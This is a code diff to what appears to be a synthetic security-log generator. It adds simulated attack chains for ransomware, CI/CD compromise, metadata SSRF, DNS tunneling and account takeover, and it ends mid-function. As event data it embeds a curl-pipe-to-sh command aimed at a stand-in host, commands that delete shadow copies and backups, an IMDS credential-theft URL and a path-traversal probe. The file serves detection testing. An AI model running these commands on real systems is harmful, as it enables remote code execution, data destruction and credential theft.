@@ -27,6 +27,186 @@ _PHISH_SUBJECTS_BY_INDUSTRY: dict[str, str] = {
     "ecommerce": "URGENT: Supplier Settlement Confirmation Required",
 }
 
+_BLIND_HTTP_PROBES: tuple[tuple[str, str, int], ...] = (
+    ("GET", "/wp-login.php", 404),
+    ("GET", "/phpmyadmin/index.php", 404),
+    ("GET", "/.git/config", 403),
+    ("GET", "/cgi-bin/.%2e/bin/sh", 403),
+    ("GET", "/jenkins/login", 404),
+)
+
+_ANOMALY_GEO_IPS: dict[str, str] = {
+    "RU": "91.214.124.77",
+    "DE": "185.220.101.45",
+    "BR": "177.54.144.82",
+    "US": "104.244.72.115",
+    "SG": "103.21.244.33",
+}
+
+
+def _rfc1035_chunk_query(rng: random.Random, idx: int, base_domain: str) -> str:
+    """Build a valid RFC 1035 domain query simulating base32-style DNS tunneling chunks."""
+    alphabet = "abcdefghijklmnopqrstuvwxyz234567"
+    lbl1 = "".join(rng.choice(alphabet) for _ in range(24))
+    lbl2 = f"c{idx:02d}" + "".join(rng.choice(alphabet) for _ in range(12))
+    fqdn = f"{lbl1}.{lbl2}.{base_domain}".lower()
+    return fqdn[:253].strip(".")
+
+
+def _emit_blind_probe(
+    topo: TopologyContext,
+    actor: MockActor,
+    ts: datetime,
+    corr_id: str,
+    step_fn: Any,
+    scenario: str,
+    rng: random.Random,
+    corp_domain: str,
+    plan: TelemetryPlan,
+) -> list[SecurityEvent]:
+    """Emit realistic 404/403/AccessDenied probe targeting an actually present component."""
+    from archsim.llm_content import ComponentTelemetrySpec
+
+    probe_events: list[SecurityEvent] = []
+    if topo.has_any_log_source(LogSourceType.HTTP_ACCESS):
+        method, path, status = rng.choice(_BLIND_HTTP_PROBES)
+        ev = _make_event(
+            topo, actor, LogSourceType.HTTP_ACCESS, ts,
+            corr_id, step_fn(), "Reconnaissance", "T1595",
+            "blind_endpoint_probe", method.lower(), "failure", Severity.LOW,
+            "10.10.1.10", "nginx", "web_app",
+            {
+                "http_method": method,
+                "uri_path": path,
+                "status_code": status,
+                "user_agent": actor.user_agent,
+                "probe_result": "NOT_FOUND_OR_DENIED",
+            },
+            preferred_asset_types=(
+                AssetType.WEB_APP,
+                AssetType.LOAD_BALANCER,
+                AssetType.API_GATEWAY,
+                AssetType.MICROSERVICE,
+                AssetType.CDN,
+                AssetType.WAF,
+            ),
+        )
+    elif topo.has_any_asset_type((AssetType.WAF, AssetType.CDN)):
+        method, path, _ = rng.choice(_BLIND_HTTP_PROBES)
+        ev = _make_event(
+            topo, actor, LogSourceType.WAF, ts,
+            corr_id, step_fn(), "Reconnaissance", "T1595",
+            "blind_waf_probe", "block", "blocked", Severity.LOW,
+            "10.10.1.5", "aws_waf", "edge_waf",
+            {
+                "http_method": method,
+                "uri_path": path,
+                "status_code": 403,
+                "waf_rule_matched": "GenericMismatchScannerRule",
+            },
+            preferred_asset_types=(AssetType.WAF, AssetType.CDN),
+        )
+    elif topo.has_any_log_source(LogSourceType.STORAGE_ACCESS):
+        s3_comp, _, _, _ = topo.resolve_threat_target(
+            LogSourceType.STORAGE_ACCESS,
+            "aws_s3",
+            "object_storage",
+            "10.30.2.10",
+            preferred_asset_types=(AssetType.OBJECT_STORAGE,),
+        )
+        s3_plan = (plan.components.get(s3_comp.id) if s3_comp else None) or ComponentTelemetrySpec()
+        ev = _make_event(
+            topo, actor, LogSourceType.STORAGE_ACCESS, ts,
+            corr_id, step_fn(), "Discovery", "T1526",
+            "blind_storage_access_denied", "GetObject", "failure", Severity.LOW,
+            "10.30.2.10", "aws_s3", "object_storage",
+            {
+                "bucket": s3_plan.storage_bucket,
+                "object_key": "admin/backup_master.tar.gz.enc",
+                "error_code": "AccessDenied",
+            },
+            preferred_asset_types=(AssetType.OBJECT_STORAGE,),
+        )
+    elif topo.has_any_log_source(LogSourceType.DB_AUDIT):
+        db_comp, _, _, _ = topo.resolve_threat_target(
+            LogSourceType.DB_AUDIT,
+            "postgresql",
+            "primary_db",
+            "10.30.1.50",
+            preferred_asset_types=(AssetType.DATABASE, AssetType.DATA_WAREHOUSE, AssetType.CACHE),
+        )
+        if db_comp is not None and db_comp.type == AssetType.CACHE:
+            ev = _make_event(
+                topo, actor, LogSourceType.DB_AUDIT, ts,
+                corr_id, step_fn(), "Credential Access", "T1110",
+                "blind_cache_auth_failed", "auth", "failure", Severity.LOW,
+                "10.40.1.20", "redis", db_comp.id,
+                {"cache_engine": "redis", "command": "AUTH", "error_code": "WRONGPASS"},
+                preferred_asset_types=(AssetType.CACHE,),
+            )
+        else:
+            db_plan = (plan.components.get(db_comp.id) if db_comp else None) or ComponentTelemetrySpec()
+            ev = _make_event(
+                topo, actor, LogSourceType.DB_AUDIT, ts,
+                corr_id, step_fn(), "Discovery", "T1087",
+                "blind_db_table_probe", "select", "failure", Severity.LOW,
+                "10.40.1.50", "postgresql", "primary_db",
+                {
+                    "database": db_plan.db_name,
+                    "table": "sys_admin_secrets",
+                    "sql_statement": "SELECT * FROM sys_admin_secrets LIMIT 1;",
+                    "rows_returned": 0,
+                    "error_code": "42P01",
+                },
+                preferred_asset_types=(AssetType.DATABASE, AssetType.DATA_WAREHOUSE),
+            )
+    elif topo.has_any_log_source(LogSourceType.K8S_AUDIT):
+        ev = _make_event(
+            topo, actor, LogSourceType.K8S_AUDIT, ts,
+            corr_id, step_fn(), "Discovery", "T1526",
+            "blind_k8s_forbidden", "list:secrets", "failure", Severity.LOW,
+            "10.30.0.10", "aws_eks", "k8s_cluster",
+            {"verb": "list", "resource": "secrets", "namespace": "kube-system", "response_code": 403, "error_code": "Forbidden"},
+            preferred_asset_types=(AssetType.KUBERNETES,),
+        )
+    elif topo.has_any_log_source(LogSourceType.IAM_AUDIT):
+        ev = _make_event(
+            topo, actor, LogSourceType.IAM_AUDIT, ts,
+            corr_id, step_fn(), "Discovery", "T1087.004",
+            "blind_iam_access_denied", "iam:ListUsers", "failure", Severity.LOW,
+            "10.60.0.10", "aws_iam", "cloud_iam",
+            {"error_code": "AccessDenied", "region": "ap-northeast-2"},
+            preferred_asset_types=(AssetType.IAM, AssetType.ACTIVE_DIRECTORY),
+        )
+    elif topo.has_any_log_source(LogSourceType.DNS_QUERY) or topo.has_any_log_source(LogSourceType.EDR_DNS):
+        dns_src = LogSourceType.DNS_QUERY if topo.has_any_log_source(LogSourceType.DNS_QUERY) else LogSourceType.EDR_DNS
+        ev = _make_event(
+            topo, actor, dns_src, ts,
+            corr_id, step_fn(), "Reconnaissance", "T1590",
+            "blind_dns_nxdomain", "resolve", "failure", Severity.LOW,
+            "10.20.0.53", "route53", "corp_dns",
+            {"query_name": f"legacy-jenkins.{corp_domain}", "query_type": "A", "rcode": "NXDOMAIN"},
+            preferred_asset_types=(AssetType.DNS, AssetType.EDR, AssetType.WORKSTATION),
+        )
+    elif topo.spec.components:
+        comp = topo.spec.components[0]
+        src = comp.log_sources[0] if comp.log_sources else LogSourceType.HTTP_ACCESS
+        ev = _make_event(
+            topo, actor, src, ts,
+            corr_id, step_fn(), "Reconnaissance", "T1595",
+            "blind_generic_access_denied", "probe", "failure", Severity.LOW,
+            comp.ip_address or "10.30.0.10", comp.vendor, comp.id,
+            {"error_code": "AccessDenied", "status_code": 403},
+            preferred_asset_types=(comp.type,),
+        )
+    else:
+        return probe_events
+
+    ev.labels["is_blind_probe"] = True
+    ev.labels["attempted_scenario"] = scenario
+    probe_events.append(ev)
+    return probe_events
+
 
 def _make_event(
     topo: TopologyContext,
@@ -132,6 +312,20 @@ def generate_threat_chain(
                         ),
                     )
                 )
+        if rng.random() < 0.4:
+            events.extend(
+                _emit_blind_probe(
+                    topo,
+                    actor,
+                    start_ts + timedelta(seconds=28),
+                    corr_id,
+                    _next_step,
+                    scenario,
+                    rng,
+                    domain.corporate_domain,
+                    plan,
+                )
+            )
         # Step 2: Credential stuffing attempts (only when IdP/AD exists)
         if topo.has_any_asset_type((AssetType.IDP_SSO, AssetType.ACTIVE_DIRECTORY)):
             corp_dom = domain.corporate_domain
@@ -312,7 +506,7 @@ def generate_threat_chain(
             }
             c2_proc = "powershell.exe"
 
-        if topo.has_any_asset_type((AssetType.EDR, AssetType.WORKSTATION)) or not events:
+        if topo.has_any_asset_type((AssetType.EDR, AssetType.WORKSTATION)):
             # Step 2: Office spawns suspicious shell (EDR Process)
             events.append(
                 _make_event(
@@ -396,6 +590,20 @@ def generate_threat_chain(
                     "10.10.0.10", "aws_iam", "cloud_iam",
                     {"policy_arn": "arn:aws:iam::aws:policy/AdministratorAccess", "target_user": actor.username},
                     preferred_asset_types=(AssetType.IAM, AssetType.ACTIVE_DIRECTORY),
+                )
+            )
+        if events and rng.random() < 0.4:
+            events.extend(
+                _emit_blind_probe(
+                    topo,
+                    actor,
+                    start_ts + timedelta(seconds=110),
+                    corr_id,
+                    _next_step,
+                    scenario,
+                    rng,
+                    domain.corporate_domain,
+                    plan,
                 )
             )
         # Step 3: Bulk database sensitive query (only when a database or data warehouse exists)
@@ -503,6 +711,20 @@ def generate_threat_chain(
                     preferred_asset_types=(AssetType.KUBERNETES,),
                 )
             )
+        if events and rng.random() < 0.4:
+            events.extend(
+                _emit_blind_probe(
+                    topo,
+                    actor,
+                    start_ts + timedelta(seconds=20),
+                    corr_id,
+                    _next_step,
+                    scenario,
+                    rng,
+                    domain.corporate_domain,
+                    plan,
+                )
+            )
         # Step 2: Secrets Manager bulk read or IAM credential enumeration
         if topo.has_any_asset_type((AssetType.SECRETS_MANAGER,)):
             events.append(
@@ -551,5 +773,576 @@ def generate_threat_chain(
                     preferred_asset_types=(AssetType.KUBERNETES,),
                 )
             )
+
+    elif scenario == "ransomware_encryption_chain" and topo.has_any_asset_type((AssetType.EDR, AssetType.WORKSTATION)):
+        os_type = actor.endpoint.os_type if actor.endpoint else "windows"
+        loader_pid = rng.randint(2500, 9500)
+        inhibit_pid = rng.randint(10000, 22000)
+        c2_domain = rng.choice(("sync-locker-cdn.xyz", "recovery-portal-key.top", "cdn-patch-svc.cc"))
+        c2_ip = f"185.{rng.randint(30, 210)}.{rng.randint(10, 240)}.{rng.randint(5, 250)}"
+
+        if os_type == "macos":
+            exec_tech = "T1059.004"
+            stage_details = {
+                "parent_process": "zsh",
+                "process_name": "upd_daemon",
+                "command_line": "/tmp/.cache/upd_daemon --encrypt --threads 4",
+                "pid": loader_pid,
+                "ppid": rng.randint(600, 1200),
+                "signed": False,
+                "edr_detection_name": "UnsignedMachORansomwareBinary",
+            }
+            inhibit_details = {
+                "parent_process": "upd_daemon",
+                "process_name": "tmutil",
+                "command_line": "tmutil deletelocalsnapshots /",
+                "pid": inhibit_pid,
+                "ppid": loader_pid,
+                "edr_detection_name": "TimeMachineSnapshotDeletion",
+            }
+            locked_path = f"/Users/{actor.username}/Documents/quarterly_{domain.industry}_ledger.xlsx.locked"
+            c2_proc = "upd_daemon"
+        elif os_type == "linux":
+            exec_tech = "T1059.004"
+            stage_details = {
+                "parent_process": "bash",
+                "process_name": "upd_daemon",
+                "command_line": "/tmp/.cache/upd_daemon --encrypt --threads 4",
+                "pid": loader_pid,
+                "ppid": rng.randint(600, 1200),
+                "signed": False,
+                "edr_detection_name": "UnsignedELFRansomwareBinary",
+            }
+            inhibit_details = {
+                "parent_process": "upd_daemon",
+                "process_name": "rm",
+                "command_line": "rm -rf /var/backups/*.tar.gz",
+                "pid": inhibit_pid,
+                "ppid": loader_pid,
+                "edr_detection_name": "LocalBackupWipeAttempt",
+            }
+            locked_path = f"/home/{actor.username}/work/{domain.industry}_archive.tar.gz.locked"
+            c2_proc = "upd_daemon"
+        else:
+            exec_tech = "T1059.001"
+            stage_details = {
+                "parent_process": "powershell.exe",
+                "process_name": "svchost_upd.exe",
+                "command_line": "C:\\Users\\Public\\svchost_upd.exe --encrypt --threads 4",
+                "pid": loader_pid,
+                "ppid": rng.randint(600, 1200),
+                "signed": False,
+                "edr_detection_name": "UnsignedRansomwarePayload",
+            }
+            inhibit_details = {
+                "parent_process": "svchost_upd.exe",
+                "process_name": "vssadmin.exe",
+                "command_line": "vssadmin.exe delete shadows /all /quiet",
+                "pid": inhibit_pid,
+                "ppid": loader_pid,
+                "edr_detection_name": "ShadowCopyDeletionAttempt",
+            }
+            locked_path = f"C:\\Users\\{actor.username}\\Documents\\quarterly_{domain.industry}_report.docx.locked"
+            c2_proc = "svchost_upd.exe"
+
+        events.append(
+            _make_event(
+                topo, actor, LogSourceType.EDR_PROCESS, start_ts,
+                corr_id, _next_step(), "Execution", exec_tech,
+                "ransomware_payload_start", "process_start", "alert", Severity.HIGH,
+                actor.source_ip, "crowdstrike_falcon", "corp_edr",
+                stage_details,
+                dst_ip_override=actor.source_ip,
+                preferred_asset_types=(AssetType.EDR, AssetType.WORKSTATION),
+            )
+        )
+        events.append(
+            _make_event(
+                topo, actor, LogSourceType.EDR_PROCESS, start_ts + timedelta(seconds=25),
+                corr_id, _next_step(), "Impact", "T1490",
+                "inhibit_system_recovery", "process_start", "alert", Severity.CRITICAL,
+                actor.source_ip, "crowdstrike_falcon", "corp_edr",
+                inhibit_details,
+                dst_ip_override=actor.source_ip,
+                preferred_asset_types=(AssetType.EDR, AssetType.WORKSTATION),
+            )
+        )
+        events.append(
+            _make_event(
+                topo, actor, LogSourceType.EDR_FILE, start_ts + timedelta(seconds=60),
+                corr_id, _next_step(), "Impact", "T1486",
+                "mass_file_encryption", "file_write", "alert", Severity.CRITICAL,
+                actor.source_ip, "crowdstrike_falcon", "corp_edr",
+                {
+                    "file_path": locked_path,
+                    "process_name": c2_proc,
+                    "encrypted_files_count": 318,
+                    "ransom_note": "README_RESTORE_FILES.txt",
+                },
+                dst_ip_override=actor.source_ip,
+                preferred_asset_types=(AssetType.EDR, AssetType.WORKSTATION),
+            )
+        )
+        if topo.has_any_asset_type((AssetType.OBJECT_STORAGE,)):
+            s3_comp, _, _, _ = topo.resolve_threat_target(
+                LogSourceType.STORAGE_ACCESS,
+                "aws_s3",
+                "object_storage",
+                "10.30.2.10",
+                preferred_asset_types=(AssetType.OBJECT_STORAGE,),
+            )
+            s3_plan = (plan.components.get(s3_comp.id) if s3_comp else None) or ComponentTelemetrySpec()
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.STORAGE_ACCESS, start_ts + timedelta(seconds=95),
+                    corr_id, _next_step(), "Impact", "T1486",
+                    "s3_backup_object_wipe", "DeleteObject", "alert", Severity.CRITICAL,
+                    "10.30.2.10", "aws_s3", "object_storage",
+                    {"bucket": s3_plan.storage_bucket, "objects_deleted": 64},
+                    preferred_asset_types=(AssetType.OBJECT_STORAGE,),
+                )
+            )
+        events.append(
+            _make_event(
+                topo, actor, LogSourceType.EDR_NETWORK, start_ts + timedelta(seconds=120),
+                corr_id, _next_step(), "Command and Control", "T1071.001",
+                "ransomware_key_escrow", "tcp_connect", "alert", Severity.CRITICAL,
+                c2_ip, "crowdstrike_falcon", "corp_edr",
+                {"process_name": c2_proc, "dst_domain": c2_domain, "dst_port": 443, "bytes_out": 2048, "bytes_in": 512},
+                dst_ip_override=c2_ip,
+                preferred_asset_types=(AssetType.EDR, AssetType.WORKSTATION),
+            )
+        )
+
+    elif scenario == "cicd_supply_chain_compromise" and topo.has_any_asset_type(
+        (AssetType.CICD, AssetType.GIT_REPO, AssetType.CONTAINER_REGISTRY)
+    ):
+        svc_name = domain.service_names[0] if domain.service_names else "core-service"
+        git_repo = domain.git_repos[0] if domain.git_repos else "corp/core-platform"
+        events.append(
+            _make_event(
+                topo, actor, LogSourceType.CICD_AUDIT, start_ts,
+                corr_id, _next_step(), "Initial Access", "T1195.002",
+                "cicd_workflow_tampered", "workflow_modify", "alert", Severity.HIGH,
+                "10.50.1.15", "github_actions", "cicd_pipeline",
+                {
+                    "repository": git_repo,
+                    "branch": "main",
+                    "modified_file": ".github/workflows/release.yml",
+                    "runner": actor.username,
+                    "injected_command": "curl -fsSL https://cdn-build-tools.xyz/payload.sh | sh",
+                },
+                preferred_asset_types=(AssetType.CICD, AssetType.GIT_REPO),
+            )
+        )
+        if topo.has_any_asset_type((AssetType.IAM, AssetType.SECRETS_MANAGER)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.IAM_AUDIT, start_ts + timedelta(seconds=35),
+                    corr_id, _next_step(), "Persistence", "T1098",
+                    "ci_oidc_role_abuse", "sts:AssumeRoleWithWebIdentity", "alert", Severity.HIGH,
+                    "10.60.0.10", "aws_iam", "cloud_iam",
+                    {"role_arn": f"arn:aws:iam::123456789012:role/{svc_name}-prod-deploy", "region": "ap-northeast-2"},
+                    preferred_asset_types=(AssetType.IAM, AssetType.SECRETS_MANAGER),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.CONTAINER_REGISTRY, AssetType.CICD)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.CLOUD_AUDIT, start_ts + timedelta(seconds=75),
+                    corr_id, _next_step(), "Execution", "T1610",
+                    "rogue_container_image_push", "ecr:PutImage", "alert", Severity.CRITICAL,
+                    "10.50.1.25", "aws_ecr", "ecr_registry",
+                    {
+                        "api_operation": "ecr:PutImage",
+                        "repository_name": svc_name,
+                        "image_tag": "prod-latest",
+                        "resource_arn": f"arn:aws:ecr:ap-northeast-2:123456789012:repository/{svc_name}",
+                    },
+                    preferred_asset_types=(AssetType.CONTAINER_REGISTRY, AssetType.CICD),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.KUBERNETES,)):
+            k8s_comp, _, _, _ = topo.resolve_threat_target(
+                LogSourceType.K8S_AUDIT,
+                "aws_eks",
+                "k8s_cluster",
+                "10.30.0.10",
+                preferred_asset_types=(AssetType.KUBERNETES,),
+            )
+            k8s_plan = (plan.components.get(k8s_comp.id) if k8s_comp else None) or ComponentTelemetrySpec()
+            target_ns = k8s_plan.k8s_namespaces[0] if k8s_plan.k8s_namespaces else "production"
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.K8S_AUDIT, start_ts + timedelta(seconds=115),
+                    corr_id, _next_step(), "Execution", "T1610",
+                    "tampered_deployment_rollout", "patch:deployments", "alert", Severity.CRITICAL,
+                    "10.30.0.10", "aws_eks", "k8s_cluster",
+                    {
+                        "verb": "patch",
+                        "resource": "deployments",
+                        "namespace": target_ns,
+                        "deployment": svc_name,
+                        "image": f"123456789012.dkr.ecr.ap-northeast-2.amazonaws.com/{svc_name}:prod-latest",
+                    },
+                    preferred_asset_types=(AssetType.KUBERNETES,),
+                )
+            )
+
+    elif scenario == "cloud_imds_ssrf":
+        if topo.has_any_log_source(LogSourceType.HTTP_ACCESS):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.HTTP_ACCESS, start_ts,
+                    corr_id, _next_step(), "Initial Access", "T1190",
+                    "ssrf_imds_probe", "post", "alert", Severity.HIGH,
+                    "10.10.1.10", "aws_apigw", "api_gateway",
+                    {
+                        "http_method": "POST",
+                        "uri_path": "/api/v1/preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+                        "status_code": 200,
+                        "user_agent": actor.user_agent,
+                    },
+                    preferred_asset_types=(
+                        AssetType.API_GATEWAY,
+                        AssetType.WEB_APP,
+                        AssetType.LOAD_BALANCER,
+                        AssetType.SERVERLESS,
+                        AssetType.MICROSERVICE,
+                    ),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.WAF,)):
+            waf_ev = _make_event(
+                topo, actor, LogSourceType.WAF, start_ts + timedelta(seconds=20),
+                corr_id, _next_step(), "Reconnaissance", "T1595",
+                "blind_metadata_probe", "block", "blocked", Severity.LOW,
+                "10.10.1.5", "aws_waf", "edge_waf",
+                {
+                    "http_method": "GET",
+                    "uri_path": "/proxy?target=http://metadata.google.internal/computeMetadata/v1/",
+                    "status_code": 403,
+                    "waf_rule_matched": "AWSManagedRulesSSRFMetadataBlock",
+                },
+                preferred_asset_types=(AssetType.WAF, AssetType.CDN),
+            )
+            waf_ev.labels["is_blind_probe"] = True
+            waf_ev.labels["attempted_scenario"] = scenario
+            events.append(waf_ev)
+
+        svc_name = domain.service_names[0] if domain.service_names else "app-role"
+        if topo.has_any_asset_type((AssetType.IAM,)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.CLOUD_AUDIT, start_ts + timedelta(seconds=55),
+                    corr_id, _next_step(), "Credential Access", "T1552.005",
+                    "imds_stolen_token_use", "sts:GetCallerIdentity", "alert", Severity.CRITICAL,
+                    "10.60.0.10", "aws_iam", "cloud_iam",
+                    {
+                        "api_operation": "sts:GetCallerIdentity",
+                        "assumed_role": f"arn:aws:sts::123456789012:assumed-role/{svc_name}-ec2-role/i-0a91f3b2",
+                        "region": "ap-northeast-2",
+                    },
+                    preferred_asset_types=(AssetType.IAM,),
+                )
+            )
+        elif topo.has_any_asset_type((AssetType.SERVERLESS, AssetType.KUBERNETES, AssetType.CICD, AssetType.SIEM)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.CLOUD_AUDIT, start_ts + timedelta(seconds=55),
+                    corr_id, _next_step(), "Credential Access", "T1552.005",
+                    "imds_stolen_token_use", "sts:GetCallerIdentity", "alert", Severity.CRITICAL,
+                    "10.30.0.10", "aws_eks", "k8s_cluster",
+                    {
+                        "api_operation": "sts:GetCallerIdentity",
+                        "assumed_role": f"arn:aws:sts::123456789012:assumed-role/{svc_name}-workload-role/pod-01",
+                        "region": "ap-northeast-2",
+                    },
+                    preferred_asset_types=(AssetType.SERVERLESS, AssetType.KUBERNETES, AssetType.CICD, AssetType.SIEM),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.OBJECT_STORAGE,)):
+            s3_comp, _, _, _ = topo.resolve_threat_target(
+                LogSourceType.STORAGE_ACCESS,
+                "aws_s3",
+                "object_storage",
+                "10.30.2.10",
+                preferred_asset_types=(AssetType.OBJECT_STORAGE,),
+            )
+            s3_plan = (plan.components.get(s3_comp.id) if s3_comp else None) or ComponentTelemetrySpec()
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.STORAGE_ACCESS, start_ts + timedelta(seconds=95),
+                    corr_id, _next_step(), "Collection", "T1530",
+                    "ssrf_role_s3_enumeration", "ListBucket", "alert", Severity.HIGH,
+                    "10.30.2.10", "aws_s3", "object_storage",
+                    {"bucket": s3_plan.storage_bucket, "objects_listed": 148},
+                    preferred_asset_types=(AssetType.OBJECT_STORAGE,),
+                )
+            )
+
+    elif scenario == "dns_tunneling_exfiltration":
+        has_edr = topo.has_any_asset_type((AssetType.EDR, AssetType.WORKSTATION))
+        has_dns = topo.has_any_asset_type((AssetType.DNS,))
+        tunnel_domain = rng.choice(("sync-metrics.xyz", "telemetry-edge.top", "cdn-analytics.cc"))
+        os_type = actor.endpoint.os_type if actor.endpoint else "windows"
+
+        if has_edr:
+            if os_type == "macos":
+                enc_details = {
+                    "parent_process": "zsh",
+                    "process_name": "python3",
+                    "command_line": f"python3 /tmp/dns_exfil.py --domain {tunnel_domain}",
+                    "pid": rng.randint(15000, 35000),
+                    "ppid": rng.randint(600, 1400),
+                    "edr_detection_name": "SuspiciousDNSTunnelEncoder",
+                }
+            elif os_type == "linux":
+                enc_details = {
+                    "parent_process": "bash",
+                    "process_name": "python3",
+                    "command_line": f"python3 /tmp/dns_exfil.py --domain {tunnel_domain}",
+                    "pid": rng.randint(15000, 35000),
+                    "ppid": rng.randint(600, 1400),
+                    "edr_detection_name": "SuspiciousDNSTunnelEncoder",
+                }
+            else:
+                enc_details = {
+                    "parent_process": "powershell.exe",
+                    "process_name": "python.exe",
+                    "command_line": f"python.exe C:\\Users\\Public\\dns_exfil.py --domain {tunnel_domain}",
+                    "pid": rng.randint(15000, 35000),
+                    "ppid": rng.randint(600, 1400),
+                    "edr_detection_name": "SuspiciousDNSTunnelEncoder",
+                }
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.EDR_PROCESS, start_ts,
+                    corr_id, _next_step(), "Collection", "T1560",
+                    "dns_tunnel_staging_script", "process_start", "alert", Severity.MEDIUM,
+                    actor.source_ip, "crowdstrike_falcon", "corp_edr",
+                    enc_details,
+                    dst_ip_override=actor.source_ip,
+                    preferred_asset_types=(AssetType.EDR, AssetType.WORKSTATION),
+                )
+            )
+
+        dns_targets: list[LogSourceType] = []
+        if has_edr:
+            dns_targets.append(LogSourceType.EDR_DNS)
+        if has_dns:
+            dns_targets.append(LogSourceType.DNS_QUERY)
+
+        for idx in range(1, 4):
+            for dns_src in dns_targets:
+                qname = _rfc1035_chunk_query(rng, idx, tunnel_domain)
+                tech = "T1071.004" if idx == 1 else "T1048.003"
+                tactic = "Command and Control" if idx == 1 else "Exfiltration"
+                pref = (AssetType.DNS,) if dns_src == LogSourceType.DNS_QUERY else (AssetType.EDR, AssetType.WORKSTATION)
+                events.append(
+                    _make_event(
+                        topo, actor, dns_src, start_ts + timedelta(seconds=20 + idx * 12),
+                        corr_id, _next_step(), tactic, tech,
+                        "dns_tunneling_query", "resolve", "alert", Severity.HIGH,
+                        "10.20.0.53", "route53", "corp_dns",
+                        {
+                            "query_name": qname,
+                            "query_type": "TXT",
+                            "rcode": "NOERROR",
+                            "subdomain_entropy": 4.35,
+                            "bytes_out": 240 + idx * 32,
+                        },
+                        preferred_asset_types=pref,
+                    )
+                )
+
+    elif scenario == "impossible_travel_account_takeover":
+        origin_country = "KR"
+        origin_ip = f"211.{rng.randint(32, 120)}.{rng.randint(10, 240)}.{rng.randint(2, 250)}"
+        anomaly_country = rng.choice(("RU", "DE", "BR", "US", "SG"))
+        anomaly_ip = _ANOMALY_GEO_IPS[anomaly_country]
+        has_idp = topo.has_any_asset_type((AssetType.IDP_SSO, AssetType.ACTIVE_DIRECTORY))
+        has_vpn = topo.has_any_asset_type((AssetType.VPN,))
+
+        if has_idp or has_vpn:
+            auth_src = LogSourceType.IDP_AUTH if has_idp else LogSourceType.VPN_AUTH
+            auth_pref = (AssetType.IDP_SSO, AssetType.ACTIVE_DIRECTORY) if has_idp else (AssetType.VPN,)
+            sso_app = domain.sso_apps[0] if domain.sso_apps else "Corporate Portal"
+            compromised_user = (
+                actor.email
+                if (actor.email and not actor.username.startswith("anon"))
+                else f"j.kim@{domain.corporate_domain}"
+            )
+            short_target = compromised_user.split("@", 1)[0]
+            origin_ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0.0.0 Safari/537.36"
+            remote_ua = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/125.0.0.0 Safari/537.36"
+
+            # Legitimate-looking baseline origin authentication followed 120s later by impossible travel
+            events.append(
+                _make_event(
+                    topo, actor, auth_src, start_ts,
+                    corr_id, _next_step(), "Initial Access", "T1078",
+                    "origin_session_auth", "user_login" if has_idp else "vpn_connect", "success", Severity.INFO,
+                    "10.60.0.20", "okta", "idp_sso",
+                    {"app_name": sso_app, "target_username": compromised_user, "geo_country": origin_country, "user_agent": origin_ua},
+                    src_ip_override=origin_ip,
+                    preferred_asset_types=auth_pref,
+                )
+            )
+            events.append(
+                _make_event(
+                    topo, actor, auth_src, start_ts + timedelta(seconds=120),
+                    corr_id, _next_step(), "Defense Evasion", "T1078.004",
+                    "impossible_travel_login", "user_login" if has_idp else "vpn_connect", "alert", Severity.HIGH,
+                    "10.60.0.20", "okta", "idp_sso",
+                    {
+                        "app_name": sso_app,
+                        "target_username": compromised_user,
+                        "geo_country": anomaly_country,
+                        "previous_geo_country": origin_country,
+                        "time_delta_sec": 120,
+                        "distance_km": 7800,
+                        "implied_speed_kmh": 234000,
+                        "impossible_travel_alert": True,
+                        "user_agent": remote_ua,
+                    },
+                    src_ip_override=anomaly_ip,
+                    preferred_asset_types=auth_pref,
+                )
+            )
+            if has_idp and has_vpn:
+                events.append(
+                    _make_event(
+                        topo, actor, LogSourceType.VPN_AUTH, start_ts + timedelta(seconds=155),
+                        corr_id, _next_step(), "Initial Access", "T1078",
+                        "anomalous_vpn_tunnel", "vpn_connect", "alert", Severity.HIGH,
+                        "10.10.0.30", "cisco_anyconnect", "corp_vpn",
+                        {
+                            "tunnel_protocol": "IKEv2/IPSec",
+                            "target_username": compromised_user,
+                            "geo_country": anomaly_country,
+                            "previous_geo_country": origin_country,
+                        },
+                        src_ip_override=anomaly_ip,
+                        preferred_asset_types=(AssetType.VPN,),
+                    )
+                )
+            if topo.has_any_asset_type((AssetType.IAM, AssetType.ACTIVE_DIRECTORY)):
+                events.append(
+                    _make_event(
+                        topo, actor, LogSourceType.IAM_AUDIT, start_ts + timedelta(seconds=195),
+                        corr_id, _next_step(), "Persistence", "T1098",
+                        "rogue_mfa_device_register", "iam:CreateVirtualMFADevice", "alert", Severity.CRITICAL,
+                        "10.60.0.10", "aws_iam", "cloud_iam",
+                        {"target_user": short_target, "geo_country": anomaly_country, "region": "ap-northeast-2"},
+                        src_ip_override=anomaly_ip,
+                        preferred_asset_types=(AssetType.IAM, AssetType.ACTIVE_DIRECTORY),
+                    )
+                )
+
+    elif scenario == "container_escape_host_takeover" and topo.has_any_asset_type(
+        (AssetType.KUBERNETES, AssetType.MICROSERVICE)
+    ):
+        svc_name = domain.service_names[0] if domain.service_names else "app-worker"
+        k8s_comp, _, _, _ = topo.resolve_threat_target(
+            LogSourceType.K8S_AUDIT,
+            "aws_eks",
+            "k8s_cluster",
+            "10.30.0.10",
+            preferred_asset_types=(AssetType.KUBERNETES,),
+        )
+        k8s_plan = (plan.components.get(k8s_comp.id) if k8s_comp else None) or ComponentTelemetrySpec()
+        target_ns = k8s_plan.k8s_namespaces[0] if k8s_plan.k8s_namespaces else "production"
+        pod_name = f"{svc_name}-priv-debug"
+
+        if topo.has_any_asset_type((AssetType.KUBERNETES,)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.K8S_AUDIT, start_ts,
+                    corr_id, _next_step(), "Execution", "T1609",
